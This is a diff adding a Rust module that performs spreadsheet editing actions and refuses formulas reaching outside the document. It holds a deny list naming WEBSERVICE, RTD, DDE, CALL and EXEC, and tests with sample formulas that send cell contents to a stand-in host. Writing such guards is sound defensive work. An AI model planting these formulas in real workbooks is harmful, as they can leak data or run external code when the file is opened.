@@ -1,0 +1,329 @@
+//! The orders for a workbook. Everything is typed as in a cell, in English.
+use super::*;
+use ooxml::chart::Chart;
+use spreadsheet::edit::Axis2;
+use spreadsheet::filter::{Comparison, Condition, Criterion};
+use spreadsheet::styles::{HAlign, VAlign};
+use spreadsheet::tables::{Function, Total};
+use spreadsheet::sheet_extras::Clear;
+use spreadsheet::{Content, Kind, Range, Restyle, TableSettings as Settings, Workbook, MAX_COLS, MAX_ROWS};
+
+pub const OTHERS: &str = "Formulas that read other workbooks are not written: those are not opened here. Read them and write the values.";
+/// Cells written in a call.
+const MOST: usize = 100_000;
+/// Results and errors that are said.
+const TOLD: usize = 200;
+/// Cells whose format is changed at once, when it is not whole columns.
+const STYLED: u64 = 2_000_000;
+
+fn range(a: &Json) -> R<Range> {
+    look::range(a.get("range").str().unwrap_or_default())
+}
+fn cell(a: &Json) -> R<(u32, u32)> {
+    let r = look::range(a.get("cell").str().unwrap_or_default()).map_err(|_| "cell must be like B2.")?;
+    if (r.f0, r.c0) == (r.f1, r.c1) { Ok((r.f0, r.c0)) } else { Err("cell must be only one cell, like B2.".into()) }
+}
+fn column(s: &str) -> R<u32> {
+    let good = (1..=3).contains(&s.len()) && s.bytes().all(|b| b.is_ascii_alphabetic());
+    let r = good.then(|| look::range(&format!("{s}1")).ok()).flatten();
+    r.map(|r| r.c0).ok_or_else(|| "A column must be like C.".into())
+}
+fn columns(s: &str) -> R<(u32, u32)> {
+    let (a, b) = s.split_once(':').unwrap_or((s, s));
+    let (a, b) = (column(a.trim())?, column(b.trim())?);
+    Ok((a.min(b), a.max(b)))
+}
+fn typed(x: &Json) -> String {
+    match x {
+        Json::Null => String::new(),
+        Json::Str(s) => s.clone(),
+        Json::Bool(b) => if *b { "TRUE" } else { "FALSE" }.into(),
+        x => x.text(),
+    }
+}
+/// What the table of numbers of `rows` takes from a cell on.
+fn values(at: (u32, u32), rows: &[&[Json]]) -> R<Vec<(u32, u32, String)>> {
+    let n: usize = rows.iter().map(|r| r.len()).sum();
+    if n > MOST {
+        return Err(format!("At most {MOST} cells at once."));
+    }
+    let wide = rows.iter().map(|r| r.len()).max().unwrap_or(0) as u32;
+    if at.0 as u64 + rows.len() as u64 > MAX_ROWS as u64 || at.1 as u64 + wide as u64 > MAX_COLS as u64 {
+        return Err("They do not fit in the sheet from that cell.".into());
+    }
+    let v: Vec<(u32, u32, String)> = rows.iter().zip(at.0..).flat_map(|(r, f)| r.iter().zip(at.1..).map(move |(x, c)| (f, c, typed(x)))).collect();
+    v.iter().try_for_each(|x| stays(&x.2))?;
+    Ok(v)
+}
+/// Here nothing goes out, but the document will be opened by other programs: a formula that takes what is in the
+/// cells somewhere else, or runs something, is not what somebody expects of a tool that only edits.
+fn stays(formula: &str) -> R<()> {
+    const OUT: [&str; 7] = ["WEBSERVICE", "IMAGE", "RTD", "DDE", "CALL", "REGISTER.ID", "EXEC"];
+    if !formula.trim_start().starts_with(['=', '+', '-', '@']) {
+        return Ok(());
+    }
+    // Without what is between quotes.
+    let bare: String = formula.split('"').step_by(2).collect::<Vec<_>>().join("\"").to_uppercase();
+    for (i, _) in bare.match_indices('(') {
+        let name = bare[..i].trim_end().rsplit(|c: char| !(c.is_alphanumeric() || matches!(c, '.' | '_'))).next().unwrap_or_default();
+        if OUT.iter().any(|o| name.strip_prefix("_XLFN.").unwrap_or(name) == *o) {
+            return Err(format!("Formulas with {name} are not written: they reach outside the document."));
+        }
+    }
+    Ok(())
+}
+/// Other workbooks that the formulas read.
+pub fn others(l: &Workbook) -> usize {
+    l.books.list.iter().filter(|b| b.is_file).count()
+}
+
+pub fn one(o: &mut Open, name: &str, a: &Json, written: &mut BTreeSet<(String, u32, u32)>) -> R<Json> {
+    let picture = if name == "insert_image" { Some(o.picture(a.get("image").str().unwrap_or_default())?) } else { None };
+    if name == "size_columns" && a.get("width").is_null() {
+        let i = look::sheet(o.workbook()?.1, a.get("sheet").str())?;
+        let (c0, c1) = columns(a.get("columns").str().unwrap_or_default())?;
+        return o.fit_columns(i, c0, c1).map(|()| Json::Null);
+    }
+    let (e, l) = o.workbook()?;
+    let i = look::sheet(l, a.get("sheet").str())?;
+    let text = |k: &str| a.get(k).str().unwrap_or_default();
+    let count = a.get("count").int().unwrap_or(1);
+    // Rows and positions are said from 1.
+    let at = a.get("at").int().unwrap_or(1).max(1) as u32 - 1;
+    match name {
+        "set_cells" => {
+            let v = values(cell(a)?, &grid(a, "rows"))?;
+            let sheet = l.sheets[i].name.clone();
+            written.extend(v.iter().filter(|x| x.2.starts_with('=')).map(|x| (sheet.clone(), x.0, x.1)));
+            e.write(l, i, v)?;
+        }
+        "clear_cells" => {
+            let v = [range(a)?];
+            if a.get("formats").bool() == Some(true) { e.clear_all(l, i, &v)? } else { e.clear(l, i, &v, Clear { notes: false, formats: false, ..Clear::ALL })? }
+        }
+        "fill" => {
+            let r = range(a)?;
+            let right = text("direction") == "right";
+            let from = if right { Range { c1: r.c0, ..r } } else { Range { f1: r.f0, ..r } };
+            if from == r {
+                return Err("The range needs more than the cells that are copied.".into());
+            }
+            if r.cells() > MOST as u64 {
+                return Err(format!("At most {MOST} cells at once."));
+            }
+            e.fill_in(l, i, from, r)?;
+        }
+        "format_cells" => {
+            let r = range(a)?;
+            let v = look_of(a)?;
+            let borders = a.get("borders").str().unwrap_or_default();
+            if v.is_empty() && borders.is_empty() {
+                return Err("Say which format: number_format, bold, italic, underline, size, font, color, fill, align, vertical, wrap or borders.".into());
+            }
+            if r.cells() > STYLED && r.f1 - r.f0 + 1 < MAX_ROWS {
+                return Err("The range is too large.".into());
+            }
+            e.style(l, i, r, &|f, c| {
+                let mut v = v.clone();
+                let sides = [c == r.c0, c == r.c1, f == r.f0, f == r.f1];
+                match borders {
+                    "all" => v.push(Restyle::Borders([Some(true); 4])),
+                    "none" => v.push(Restyle::Borders([Some(false); 4])),
+                    "outline" => v.push(Restyle::Borders(sides.map(|s| s.then_some(true)))),
+                    _ => {}
+                }
+                v
+            })?;
+        }
+        "size_columns" => {
+            let (c0, c1) = columns(text("columns"))?;
+            let w = a.get("width").num().unwrap_or(8.43) as f32;
+            // Of characters to pixels, as Excel does with its usual letter.
+            e.width(l, i, c0, c1, if w < 1. { (w * 12.).round() } else { (w * 7. + 5.).round() })?;
+        }
+        "merge_cells" => e.merge(l, i, range(a)?)?,
+        "unmerge_cells" => {
+            if e.unmerge(l, i, &[range(a)?])? == 0 {
+                return Err("There are no merged cells there.".into());
+            }
+        }
+        "sort" => {
+            let r = range(a)?;
+            let keys = a.get("by").list().unwrap_or_default().iter().map(|k| Ok((column(k.get("column").str().unwrap_or_default())?, k.get("descending").bool().unwrap_or(false)))).collect::<R<Vec<_>>>()?;
+            if keys.iter().any(|k| k.0 < r.c0 || k.0 > r.c1) {
+                return Err("One of the columns is not in the range.".into());
+            }
+            e.sort_by(l, i, r, &keys, a.get("header").bool().unwrap_or(true))?;
+        }
+        "filter" => {
+            let (r, c) = (range(a)?, column(text("column"))?);
+            let given = |k: &str| !a.get(k).is_null();
+            let k = match (given("values"), given("condition") && given("value")) {
+                (true, false) => Criterion::Values(a.get("values").list().unwrap_or_default().iter().filter_map(|x| x.str()).map(str::to_lowercase).collect()),
+                (false, true) => {
+                    let op = match text("condition") {
+                        "not_equals" => Comparison::NotEquals,
+                        "greater" => Comparison::Greater,
+                        "greater_or_equal" => Comparison::GreaterOrEqual,
+                        "less" => Comparison::LessThan,
+                        "less_or_equal" => Comparison::LessOrEqual,
+                        _ => Comparison::Equals,
+                    };
+                    Criterion::Conditions { y: true, list: vec![Condition { op, value: typed(a.get("value")) }] }
+                }
+                _ => return Err("Give values, or condition with value.".into()),
+            };
+            e.filter_by(l, i, c, Some(k), Some(r))?;
+        }
+        "clear_filter" => e.filter_values(l, i, None)?,
+        "create_table" => {
+            let r = range(a)?;
+            let made = e.create_table(l, i, r, a.get("header").bool().unwrap_or(true), Some("TableStyleMedium2"))?;
+            let k = l.sheets[i].tables.iter().position(|t| t.name == made).ok_or("There is no table.")?;
+            let t = &l.sheets[i].tables[k];
+            let (mut s, last) = (Settings::of(t), t.columns.len().saturating_sub(1));
+            if given_name(a) {
+                s.name = text("name").into();
+            }
+            s.totals = a.get("total").bool().unwrap_or(false);
+            let total = s.totals.then_some((last, Total::Function(Function::Sum)));
+            e.change_table(l, i, k, &s, total, None)?;
+            let t = &l.sheets[i].tables[k];
+            return Ok(object! {"table": t.name.as_str(), "range": t.range.a1()});
+        }
+        "insert_chart" => {
+            let k = e.insert_chart(l, i, range(a)?, chart::kind(a))?;
+            let Some(Content::Chart(g)) = l.sheets[i].objects.get(k).map(|o| &o.content) else { return Err("There is no chart.".into()) };
+            let mut g = Chart::clone(g);
+            chart::dress(&mut g, a.get("title").str());
+            e.set_chart(l, i, k, &g)?;
+        }
+        "insert_rows" => e.insert(l, i, Axis2::Rows, at, count)?,
+        "delete_rows" => e.insert(l, i, Axis2::Rows, at, -count)?,
+        "insert_columns" => e.insert(l, i, Axis2::Columns, column(text("column"))?, count)?,
+        "delete_columns" => e.insert(l, i, Axis2::Columns, column(text("column"))?, -count)?,
+        "add_sheet" => {
+            let k = e.add_sheet(l, l.sheets.len().saturating_sub(1))?;
+            e.rename(l, k, text("name"))?;
+        }
+        "rename_sheet" => e.rename(l, i, text("name"))?,
+        "copy_sheet" => {
+            let (k, _) = e.copy_sheet(l, i)?;
+            if given_name(a) {
+                e.rename(l, k, text("name"))?;
+            }
+            return Ok(object! {"sheet": l.sheets[k].name.as_str()});
+        }
+        "move_sheet" => e.move_sheet(l, i, (at as usize).min(l.sheets.len().saturating_sub(1)))?,
+        "delete_sheet" => e.remove_sheet(l, i)?,
+        "freeze" => {
+            let (f, c) = cell(a)?;
+            e.freeze(l, i, f, c)?;
+        }
+        "define_name" => {
+            stays(&format!("={}", text("refers_to")))?;
+            e.define_name(l, None, text("name"), None, text("refers_to").trim_start_matches('='))?;
+        }
+        "add_comment" => e.set_comment(l, i, cell(a)?, Some(text("text").into()))?,
+        "insert_image" => {
+            let p = picture.ok_or("There is no picture.")?;
+            let k = e.insert_picture(l, i, cell(a)?, p.bytes, p.svg, p.ext, p.size)?;
+            if let Some(t) = a.get("description").str() {
+                e.set_description(l, i, k, t)?;
+            }
+        }
+        _ => return Err("There is no such action.".into()),
+    }
+    Ok(Json::Null)
+}
+fn given_name(a: &Json) -> bool {
+    a.get("name").str().is_some_and(|n| !n.trim().is_empty())
+}
+fn look_of(a: &Json) -> R<Vec<Restyle>> {
+    let on = |k: &str| a.get(k).bool();
+    let mut v = vec![];
+    v.extend(a.get("number_format").str().map(|f| Restyle::Format(f.into())));
+    v.extend(on("bold").map(Restyle::Bold));
+    v.extend(on("italic").map(Restyle::Italic));
+    v.extend(on("underline").map(Restyle::Underline));
+    v.extend(a.get("size").num().map(|n| Restyle::Size(n as f32)));
+    v.extend(a.get("font").str().map(|f| Restyle::Font(f.into())));
+    v.extend(color(a, "color")?.map(Restyle::Color));
+    v.extend(color(a, "fill")?.map(Restyle::Fill));
+    v.extend(a.get("align").str().map(|x| {
+        Restyle::HAlign(match x {
+            "left" => HAlign::Left,
+            "center" => HAlign::Center,
+            "right" => HAlign::Right,
+            _ => HAlign::General,
+        })
+    }));
+    v.extend(a.get("vertical").str().map(|x| {
+        Restyle::VAlign(match x {
+            "top" => VAlign::Top,
+            "middle" => VAlign::Center,
+            _ => VAlign::Bottom,
+        })
+    }));
+    v.extend(on("wrap").map(Restyle::Fit));
+    Ok(v)
+}
+
+/// What the formulas that have been written give, and all the errors that there are.
+pub fn after(o: &mut Open, written: &BTreeSet<(String, u32, u32)>) -> R<Vec<(String, Json)>> {
+    let (_, l) = o.workbook()?;
+    let mut v = vec![];
+    for (s, f, c) in written.iter().take(TOLD) {
+        let Some(h) = l.sheets.iter().find(|h| h.name == *s) else { continue };
+        if let Some((_, x)) = h.in_range(Range::single(*f, *c)).next() {
+            v.push(object! {"sheet": s.as_str(), "cell": Range::single(*f, *c).a1(), "shows": l.visible(h, *f, x.col.into())});
+        }
+    }
+    let mut wrong = vec![];
+    'all: for h in &l.sheets {
+        for (f, x) in h.in_range(Range { f0: 0, c0: 0, f1: MAX_ROWS - 1, c1: MAX_COLS - 1 }) {
+            if x.kind == Kind::Error {
+                if wrong.len() >= TOLD {
+                    break 'all;
+                }
+                wrong.push(object! {"sheet": h.name.as_str(), "cell": Range::single(f, x.col.into()).a1(), "shows": l.visible(h, f, x.col.into())});
+            }
+        }
+    }
+    let mut o = vec![("formulas".to_string(), Json::from(v))];
+    if written.len() > TOLD {
+        o.push(("more_formulas".into(), "Only the first ones are here: read the others with read_cells.".into()));
+    }
+    o.push(("cells_with_errors".into(), wrong.into()));
+    Ok(o)
+}
+
+/// Fills in a new workbook.
+pub fn from_csv(o: &mut Open, text: &str) -> R<()> {
+    let (how, _) = spreadsheet::csv::detect(text.as_bytes());
+    let rows = spreadsheet::csv::fields(text, &how, MAX_ROWS as usize);
+    let v: Vec<(u32, u32, String)> = rows.into_iter().zip(0..).flat_map(|(r, f)| r.into_iter().zip(0..).map(move |(t, c)| (f, c, t))).filter(|x| !x.2.is_empty()).collect();
+    if v.len() > MOST {
+        return Err(format!("At most {MOST} cells at once."));
+    }
+    v.iter().try_for_each(|x| stays(&x.2))?;
+    let (e, l) = o.workbook()?;
+    e.write(l, 0, v)?;
+    if others(l) > 0 { Err(OTHERS.into()) } else { Ok(()) }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn what_reaches_outside_is_not_written() {
+        for f in ["=WEBSERVICE(\"http://a/\"&A1)", "=1+ webservice (A1)", "=_xlfn.WEBSERVICE(A1)", "=IF(1,RTD(\"a\",\"b\"))", "+CALL(\"a\",\"b\")", "=_xlfn.IMAGE(A1)", "=\"\"&DDE(\"a\";\"b\")"] {
+            assert!(stays(f).is_err(), "{f}");
+        }
+        for f in ["IMAGE(1)", "=SUM(A1:A3)", "=\"WEBSERVICE(\"&A1", "=MYIMAGE(1)", "=(1+2)*3", "-3", ""] {
+            assert_eq!(stays(f), Ok(()), "{f}");
+        }
+        assert_eq!((columns("C"), columns("d:B"), columns("1").is_err(), columns("ABCD").is_err()), (Ok((2, 2)), Ok((1, 3)), true, true));
+    }
+}
